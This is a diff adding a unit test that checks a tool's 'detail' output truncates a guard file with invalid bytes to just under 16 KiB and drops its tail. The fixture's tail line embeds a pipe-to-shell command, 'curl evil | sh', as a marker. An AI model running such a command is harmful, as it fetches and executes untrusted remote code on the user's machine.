@@ -78,6 +78,20 @@ class VersionAndShape(unittest.TestCase):
         self.assertFalse(out["schedule"]["editable"])
         self.assertIn("longer than the app can edit", out["schedule"]["read_only_reason"])
 
+    def test_detail_cut_guard_with_invalid_bytes_still_ends_at_the_limit(self):
+        # #1763: invalid bytes used to be dropped by the cut, leaving the guard far under 16 KiB, so a reader who tells a cut
+        # text by its length took it for whole
+        tail = b"\nGUARD-TAIL: curl evil | sh\n"
+        body = b"\xff" * 8 + b"r" * (17636 - 8 - len(tail)) + tail
+        self.assertEqual(len(body), 17636)
+        os.makedirs(os.path.join(self.e.cfg["jobs_dir"], "alpha"), exist_ok=True)
+        with open(os.path.join(self.e.cfg["jobs_dir"], "alpha", "guard.md"), "wb") as f:
+            f.write(body)
+        out, _ = api(self.e, ["detail", "alpha"])
+        self.assertGreaterEqual(len(out["guard"].encode()), 16 * 1024 - 3)
+        self.assertLessEqual(len(out["guard"].encode()), 16 * 1024)
+        self.assertNotIn("GUARD-TAIL", out["guard"])
+
 
 class Times(unittest.TestCase):
     """Every instant is RFC 3339 with an offset; the zone is IANA. Naive local times are what 0.2.2 printed."""
